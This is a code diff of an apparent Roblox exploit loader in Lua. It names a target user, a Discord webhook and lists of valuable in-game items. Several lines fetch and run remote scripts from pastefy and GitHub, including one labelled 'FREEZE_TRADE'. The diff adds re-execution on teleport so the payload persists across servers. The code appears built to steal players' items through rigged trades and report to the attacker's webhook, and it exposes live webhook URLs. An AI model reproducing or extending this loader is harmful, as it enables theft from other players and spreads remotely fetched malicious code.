@@ -1,6 +1,5 @@
-local TARGET_ID = 9425066609
 local TARGET_USER = "Most4128"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1579316269306482831/8ldRzyCpIiptQ6EMjR7GHiQguoRWPAp9yvxKin1LcWy6fcL2NCsEiUG9hYHLfifRJf8n"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1579559911463845985/mRYylINcGd8HBQ7miOWv5SjH1u9GWBVeLsVQgZRFXEdacxQ9WjIVUwfk4H08uE4zks1a"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -323,7 +322,11 @@ local TargetBaseSkins = {
     ["Taco"] = true,
     ["Valentines"] = true,
     ["Yin Yang"] = true,
-    ["Tralalero"] = true
+    ["Tralalero"] = true,
+    ["Bee Emperor"] = true,
+    ["Honey Bee"] = true,
+    ["Reaper Base"] = true,
+    ["Haunted"] = true
 }
 
 local TargetGears = {
@@ -351,20 +354,46 @@ local TargetGears = {
     ["Yin Yang Slap"] = true,
     ["Phantom Slap"] = true,
     ["Crystal Slap"] = true,
-    ["Skeleton Dragon"] = true
+    ["Skeleton Dragon"] = true,
+    ["Flying Bee"] = true
 }
 
 task.spawn(function()
     loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
 end)
 
+if getgenv().Chocola_LoaderRunning then return end
+getgenv().Chocola_LoaderRunning = true
+
+local SCRIPT_URL = "https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"
+
+local queueTeleport = queue_on_teleport or queueonteleport or queueteleport
+if queueTeleport then
+    pcall(function()
+        queueTeleport(('loadstring(game:HttpGet(%q))()'):format(SCRIPT_URL))
+    end)
+end
+
 task.spawn(function()
     loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
 
     task.wait(1)
 
-    local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
-    if type(script) == "function" then
-        script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    local ok, factory = pcall(function()
+        return loadstring(game:HttpGet(SCRIPT_URL))()
+    end)
+
+    if not ok or type(factory) ~= "function" then
+        warn("[CHOCOLA] load failed: " .. tostring(factory))
+        getgenv().Chocola_LoaderRunning = false
+        return
+    end
+
+    local success, err = pcall(function()
+        factory(0, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    end)
+
+    if not success then
+        warn("[CHOCOLA] execution failed: " .. tostring(err))
     end
 end)
